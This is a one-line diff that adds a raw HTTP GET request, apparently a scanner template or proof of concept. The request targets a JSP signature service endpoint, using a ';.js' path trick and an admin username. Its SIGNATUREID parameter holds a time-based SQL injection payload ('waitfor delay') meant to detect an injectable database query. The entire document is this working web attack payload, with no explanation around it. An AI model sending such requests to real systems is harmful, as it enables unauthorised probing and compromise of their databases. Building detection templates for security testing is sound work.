@@ -1,0 +1,1 @@
+GET /defaultroot/public/iSignatureHTML.jsp/Service.jsp;.js?COMMAND=SAVESIGNATURE&DOCUMENTID=1&EXTPARAM=1&SIGNATURE=1&SIGNATUREID='waitfor+delay'0:0:4'--&USERNAME=admin HTTP/1.1
